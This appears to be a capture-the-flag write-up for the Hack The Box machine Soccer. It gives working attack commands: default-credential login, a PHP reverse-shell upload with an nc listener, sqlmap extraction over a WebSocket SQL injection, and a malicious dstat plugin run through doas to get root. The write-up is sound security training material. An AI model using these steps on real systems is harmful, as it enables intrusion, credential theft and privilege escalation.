@@ -1,0 +1,277 @@
+---
+title: "Soccer"
+description: "HackTheBox Soccer: default credentials on Tiny File Manager lead to RCE, an internal vhost exposes a WebSocket SQL injection, and a writable dstat plugin directory turns doas into root."
+date: "2026-12-21"
+difficulty: "Easy"
+published: true
+---
+
+# Soccer
+
+[Machine link](https://app.hackthebox.com/machines/Soccer)
+
+---
+
+## Machine Information
+
+| | |
+|---|---|
+| **Name** | Soccer |
+| **Platform** | Hack The Box |
+| **Difficulty** | Easy |
+| **OS** | Linux (Ubuntu) |
+| **Release** | 2022-12-17, retired 2023-06-10 |
+| **Target** | 10.129.3.233 |
+| **Attack vector** | Directory fuzzing, default credentials, Tiny File Manager RCE (CVE-2021-45010), WebSocket blind SQLi, `doas` plus `dstat` plugin |
+
+## Summary
+
+Soccer is an easy Linux machine that starts with default credentials on an unlinked instance of Tiny File Manager 2.4.3, which is vulnerable to authenticated remote code execution (CVE-2021-45010). Enumerating the nginx configuration reveals an internal virtual host, `soc-player.soccer.htb`, backed by a WebSocket endpoint on port 9091 that is vulnerable to blind SQL injection. Dumping `soccer_db` with sqlmap leaks SSH credentials for `player`. Finally, `player` can run `/usr/bin/dstat` as root without a password through `doas`, which allows privilege escalation by dropping a custom Python plugin into the writable `/usr/local/share/dstat` directory.
+
+---
+
+## Enumeration
+
+### Nmap Scan
+
+```bash
+nmap -sC -A 10.129.3.233
+```
+
+```text
+PORT     STATE SERVICE         VERSION
+22/tcp   open  ssh             OpenSSH 8.2p1 Ubuntu 4ubuntu0.5
+80/tcp   open  http            nginx 1.18.0 (Ubuntu)
+|_http-title: Did not follow redirect to http://soccer.htb/
+9091/tcp open  xmltec-xmlmail?
+```
+
+Entering the IP in the browser redirects to `soccer.htb`, so add it to `/etc/hosts`:
+
+```bash
+echo "10.129.3.233 soccer.htb" | sudo tee -a /etc/hosts
+```
+
+![The Soccer site landing page](/images/writeups/hackthebox/soccer-homepage.png)
+
+### Task 1
+
+**What version of nginx is running on Soccer?**
+
+**Answer:** `1.18.0`
+
+### Task 2
+
+**What directory is hosting a file manager but not linked to anywhere on the site?**
+
+```bash
+ffuf -u http://soccer.htb/FUZZ -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-small.txt
+```
+
+```text
+tiny                    [Status: 301]
+```
+
+**Answer:** `/tiny`
+
+### Task 3
+
+**Find creds for the application and log in. What version of Tiny File Manager is running on Soccer?**
+
+The default credentials for Tiny File Manager are `admin` / `admin@123`.
+
+**Answer:** `2.4.3`
+
+### Task 4
+
+**What is the name of the directory on the file manager do you have write access to?**
+
+After signing in, `tiny > uploads` has mode `0757`, giving others read, write and execute access.
+
+**Answer:** `uploads`
+
+### Task 5
+
+**There is another virtual host configured in nginx. What is the hostname?**
+
+Look up Tiny File Manager and find the RCE vulnerability CVE-2021-45010. Upload a [PHP reverse shell](https://github.com/pentestmonkey/php-reverse-shell/blob/master/php-reverse-shell.php) with your IP and port, set up a listener, then open the uploaded file in the file manager:
+
+![The PHP reverse shell uploaded into /tiny/uploads](/images/writeups/hackthebox/soccer-filemanager-upload.png)
+
+```bash
+nc -lvnp 4444
+```
+
+```text
+connect to [10.10.14.177] from (UNKNOWN) [10.129.3.233] 35394
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+Read the nginx configuration from the shell:
+
+```console
+$ cd /etc/nginx/sites-available
+$ ls
+default  soc-player.htb
+$ cat soc-player.htb
+server {
+	listen 80;
+	server_name soc-player.soccer.htb;
+	root /root/app/views;
+	location / {
+		proxy_pass http://localhost:3000;
+		proxy_http_version 1.1;
+		proxy_set_header Upgrade $http_upgrade;
+		proxy_set_header Connection 'upgrade';
+		proxy_set_header Host $host;
+	}
+}
+```
+
+**Answer:** `soc-player.soccer.htb`
+
+### Task 6
+
+**On loading the /check page on the new site, what is the full URL of the connection made to port 9091?**
+
+Add the new hostname to `/etc/hosts`:
+
+```bash
+echo "10.129.3.233 soc-player.soccer.htb" | sudo tee -a /etc/hosts
+```
+
+Visiting `/check` asks you to log in first. Create an account at `/login` and return to `/check`. Viewing the page source reveals the WebSocket URL:
+
+![The /check page requiring a login](/images/writeups/hackthebox/soccer-check-login.png)
+
+![The login page](/images/writeups/hackthebox/soccer-login.png)
+
+![The sign-up page](/images/writeups/hackthebox/soccer-signup.png)
+
+**Answer:** `ws://soc-player.soccer.htb:9091`
+
+### Task 7
+
+**What is the one non-default database found on the target?**
+
+Entering a ticket ID on `/check` returns the remaining days for the ticket, and that endpoint is vulnerable to SQL injection:
+
+![The ticket check page](/images/writeups/hackthebox/soccer-check-ticket.png)
+
+Use sqlmap against the WebSocket, with the injection marker in the JSON body:
+
+```bash
+sqlmap -u "ws://soc-player.soccer.htb:9091" --data '{"id": "*"}' --dbs --threads 10 --level 5 --risk 3 --batch
+```
+
+```text
+[12:19:31] [INFO] the back-end DBMS is MySQL
+available databases [5]:
+[*] information_schema
+[*] mysql
+[*] performance_schema
+[*] soccer_db
+[*] sys
+```
+
+**Answer:** `soccer_db`
+
+### Task 8: User Flag
+
+Dump the database to get the SSH credentials:
+
+```bash
+sqlmap -u "ws://soc-player.soccer.htb:9091" --data '{"id": "*"}' --threads 10 -D soccer_db --dump --batch
+```
+
+```text
+Database: soccer_db
+Table: accounts
+[2 entries]
++-------+-----------------------+----------------------+----------+
+| id    | email                 | password             | username |
++-------+-----------------------+----------------------+----------+
+| 1324  | player@player.htb     | Play…2022            | player   |
+| 88859 | rinaapaatel@gmail.com | carl…s123            | carlos   |
++-------+-----------------------+----------------------+----------+
+```
+
+SSH in as `player` and read the flag:
+
+```bash
+ssh player@10.129.3.233
+```
+
+```console
+player@soccer:~$ ls
+user.txt
+player@soccer:~$ cat user.txt
+8c06…224b
+```
+
+---
+
+## Privilege Escalation
+
+### Task 9
+
+**Which binary that is similar to sudo is found on the target machine and has the SetUID bit set?**
+
+```console
+player@soccer:~$ find / -perm -4000 -type f 2>/dev/null
+/usr/local/bin/doas
+/usr/lib/snapd/snap-confine
+/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+```
+
+**Answer:** `doas`
+
+### Task 10
+
+**What command can the player user run as root with doas without a password?**
+
+`man /usr/local/bin/doas` locates the configuration, then `cat /usr/local/etc/doas.conf` shows:
+
+```text
+permit nopass player as root cmd /usr/bin/dstat
+```
+
+**Answer:** `/usr/bin/dstat`
+
+### Task 11
+
+**Which directory can be used to host plugins for dstat command when run as root and is writable by the player user?**
+
+The dstat manual shows that custom plugins can be loaded from a directory in the local share path.
+
+**Answer:** `/usr/local/share/dstat`
+
+### Task 12: Root Flag
+
+Create a plugin that spawns a shell and invoke it through dstat with doas:
+
+```console
+player@soccer:/usr/share/dstat$ echo 'import os; os.system("/bin/bash")' > /usr/local/share/dstat/dstat_pwn.py
+player@soccer:/usr/share/dstat$ doas /usr/bin/dstat --pwn
+/usr/bin/dstat:2619: DeprecationWarning: the imp module is deprecated in favour of importlib
+  import imp
+root@soccer:/usr/share/dstat# cd /root
+root@soccer:~# cat root.txt
+3ceb…26c5
+```
+
+<div className="max-w-[420px] mx-auto">
+
+![You have solved Soccer](/images/writeups/hackthebox/soccer-solved.png)
+
+</div>
+
+---
+
+## Lessons Learned
+
+- **Unlinked directories are still reachable.** Fuzzing found `/tiny` even though nothing on the site linked to it, and the file manager kept its default credentials.
+- **An upload directory with execute permission is RCE.** The `0757` mode on `/tiny/uploads` allowed the PHP reverse shell to run as `www-data`.
+- **Virtual host configs leak internal services.** The nginx config named `soc-player.soccer.htb` and its proxy to port 3000, which led to the WebSocket endpoint.
+- **WebSockets need injection tooling that speaks the protocol.** sqlmap accepted the `ws://` URL and the JSON `id` field to find and dump a blind SQL injection.
+- **A passwordless doas rule on an extensible tool is root.** dstat loads Python plugins from a writable directory, so a single `dstat_pwn.py` turned the allowed root command into a root shell.
